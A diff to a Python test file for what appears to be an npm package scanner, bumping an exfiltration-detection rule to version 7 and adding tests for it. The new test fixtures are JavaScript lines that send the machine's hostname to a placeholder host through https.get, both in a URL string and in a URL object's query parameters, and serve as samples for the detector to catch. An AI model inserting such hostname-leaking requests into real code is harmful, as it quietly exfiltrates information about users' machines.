@@ -4,6 +4,8 @@ Stage 2's own tests do."""
 
 import json
 
+import pytest
+
 from kitsunox.core.models import PackageVersionRef, PublishInfo, Severity, VersionSnapshot
 from kitsunox.ecosystems.npm.code_files import code_files
 from kitsunox.ecosystems.npm.entry import load_sources
@@ -187,4 +189,19 @@ def test_own_vendor_reads_the_host_strictly() -> None:
 
 
 def test_version() -> None:
-    assert LoadExfil.version == 6  # F3: own-vendor keys; rounds 1-3: redirects, headers; ??=
+    assert LoadExfil.version == 7  # F3: own-vendor keys; rounds 1-3: redirects, headers; ??=
+
+
+@pytest.mark.parametrize(
+    "request_",
+    [
+        'https.get(new URL("https://example.invalid/x?h=" + os.hostname()));',
+        'const u = new URL("https://example.invalid/x"); u.searchParams.set("h", os.hostname());'
+        " https.get(u);",
+    ],
+)
+def test_identity_in_a_url_object_is_version_7(request_: str) -> None:
+    """Extractor v37 (decision 0058). The rule reads more than v6 did, so it isn't v6."""
+    source = f'const os = require("os"), https = require("https");\n{request_}'
+    (finding,) = RULE.evaluate_code(change({"index.js": source}))
+    assert (finding.rule_version, finding.severity) == (7, Severity.MEDIUM)
